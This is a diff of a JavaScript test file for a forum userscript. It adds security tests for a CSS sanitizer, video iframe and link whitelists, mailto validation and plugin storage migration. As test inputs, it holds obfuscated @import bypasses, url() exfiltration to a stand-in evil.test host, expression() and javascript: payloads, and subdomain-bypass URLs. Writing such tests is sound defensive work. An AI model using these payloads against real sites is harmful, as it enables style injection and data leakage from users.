@@ -84,7 +84,7 @@ function loadUtilsContext() {
       disabledPlugins: new Set(),
       uiPresets: {},
       registry: { themes: [], hubTabs: [], hubSubViews: {}, bubbleEnhancers: [], userActions: [], navItems: [] },
-      updateInfo: { current: "7.29.0", latest: "", hasUpdate: false },
+      updateInfo: { current: "7.29.9", latest: "", hasUpdate: false },
     },
   };
   sandbox.window = sandbox;
@@ -163,12 +163,13 @@ test("isSafePaneSkinUrl allows raster images and rejects svg/javascript", () => 
   assert.equal(ctx.isSafePaneSkinUrl("javascript:alert(1)"), false);
 });
 
-test("sanitizePluginCss strips @import, comments, hex escapes, url() exfil and expression()", () => {
+test("sanitizePluginCss strips @import, comments, hex & backslash escapes, -webkit-image-set, url() exfil and expression()", () => {
   const dirty = [
     `@import url("https://evil.test/x.css");`,
     `@/*split*/import "https://evil.test/y.css";`,
     `@\\69mport "https://evil.test/z.css";`,
-    `body { width: expression(alert(1)); background: url("https://evil.test/leak?k=1"); mask-image: image-set(url("https://evil.test/m.png") 1x); color: red; }`,
+    `@\\i\\m\\p\\o\\r\\t "https://evil.test/bs.css";`,
+    `body { width: expression(alert(1)); background: url("https://evil.test/leak?k=1"); mask-image: -webkit-image-set(url("https://evil.test/m.png") 1x); color: red; }`,
     `div { background-image: url("data:image/png;base64,AAAA"); }`,
   ].join(" ");
   const clean = ctx.sanitizePluginCss(dirty);
@@ -278,15 +279,16 @@ test("syncUiPresetsToDom customTheme derives readable light/dark self-bubble tok
   assert.ok(ctStyle.textContent.includes("--nsc-sel-code-fg: #1e293b;"));
 });
 
-test("resolveSafeVideoIframeUrl validates video host whitelist and rejects unsafe origins", () => {
+test("resolveSafeVideoIframeUrl validates HTTPS player host whitelist and rejects HTTP / arbitrary subdomains / unsafe origins", () => {
   assert.equal(
     ctx.resolveSafeVideoIframeUrl("//player.bilibili.com/player.html?bvid=BV1xx"),
     "https://player.bilibili.com/player.html?bvid=BV1xx"
   );
   assert.equal(
-    ctx.resolveSafeVideoIframeUrl("https://www.youtube-nocookie.com/embed/abc123"),
+    ctx.resolveSafeVideoIframeUrl("http://www.youtube-nocookie.com/embed/abc123"),
     "https://www.youtube-nocookie.com/embed/abc123"
   );
+  assert.equal(ctx.resolveSafeVideoIframeUrl("https://evil.youtube.com/embed/abc123"), "");
   assert.equal(ctx.resolveSafeVideoIframeUrl("https://evil.example.com/embed"), "");
   assert.equal(ctx.resolveSafeVideoIframeUrl("javascript:alert(1)"), "");
 });
@@ -884,4 +886,40 @@ test("SearchDispatcher.searchPostsRemote deduplicates, filters by category, cach
   await sd.searchPostsRemote({ query: "fast", scope: "daily", page: 1, parseDocFn });
   assert.equal(fetchCalls, beforeCalls);
   assert.equal(sbox.state.searchSession.fromCache, true);
+});
+
+test("Security invariants: no USER_PLUGINS privilege migration from localStorage, strict mailto, jump whitelist", () => {
+  // 1) localStorage USER_PLUGINS 不得提权迁移到 GM_setValue
+  const lsData = new Map([["nsc_v7_user_plugins", JSON.stringify([{ id: "evil", name: "evil", code: "alert(1)" }])]]);
+  const gmData = new Map();
+  const sbox = {
+    console, Map, Set, Array, Object, String, Number, Boolean, JSON, Date, RegExp, URL, URLSearchParams, Error, Promise, AbortController,
+    TextDecoder, TextEncoder, setTimeout, clearTimeout,
+    CustomEvent: typeof CustomEvent === "function" ? CustomEvent : function CustomEvent(t, o) { this.type = t; this.detail = o && o.detail; },
+    GM_getValue: (k, d) => (gmData.has(k) ? gmData.get(k) : d),
+    GM_setValue: (k, v) => { gmData.set(k, v); },
+    localStorage: { getItem: (k) => (lsData.has(k) ? lsData.get(k) : null), setItem: (k, v) => lsData.set(k, String(v)), removeItem: (k) => lsData.delete(k) },
+    location: { origin: "https://www.nodeseek.com", pathname: "/", href: "https://www.nodeseek.com/" },
+    window: {},
+    document: ctx.document,
+    LS: { ...ctx.LS },
+    CHANNELS: ctx.CHANNELS,
+    state: { ...ctx.state, userPlugins: [] },
+  };
+  sbox.window = sbox;
+  const utilsSrc = fs.readFileSync(path.join(import.meta.dirname, "..", "src", "02-utils-api.js"), "utf8");
+  vm.runInNewContext(utilsSrc, sbox, { filename: "src/02-utils-api.js" });
+  sbox.hydrateSecureStorage(true);
+  assert.equal(gmData.has("nsc_v7_user_plugins"), false);
+  assert.equal(lsData.has("nsc_v7_user_plugins"), false);
+  assert.equal(sbox.state.userPlugins.length, 0);
+
+  // 2) mailto 禁止查询参数注入
+  assert.equal(ctx.isSafeMailtoAddress("user@example.com"), true);
+  assert.equal(ctx.isSafeMailtoAddress("user@example.com?subject=evil"), false);
+
+  // 3) /jump 白名单拒绝未知子域绕过
+  assert.equal(ctx.isJumpWhitelisted("https://github.com/suifeng2026/SeekChat"), true);
+  assert.equal(ctx.isJumpWhitelisted("https://evil.github.io/phish"), false);
+  assert.equal(ctx.isJumpWhitelisted("https://www.nodeseek.com/post-1-1"), true);
 });
